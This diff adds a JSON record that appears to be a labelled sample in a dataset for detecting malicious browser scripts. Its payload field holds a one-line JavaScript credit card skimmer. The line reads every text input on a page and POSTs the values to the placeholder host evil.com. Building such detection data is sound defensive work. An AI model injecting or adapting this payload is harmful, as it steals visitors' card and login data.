@@ -1,0 +1,11 @@
+{
+  "trace_id": "adversarial_skimmer_data_exfil_0",
+  "preset": "skimmer_data_exfil",
+  "description": "Credit card skimmer pattern",
+  "category": "skimmer",
+  "payload": "document.querySelectorAll(\"input[type=text]\").forEach(e=>{fetch(\"https://evil.com/steal\",{method:\"POST\",body:e.value})})",
+  "payload_hash": "e3e1067da3a0d75767fbc0255a79e4f095f3563f278001b901aa8e17f0805292",
+  "generated_at": "2026-12-27T05:13:26.213160+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
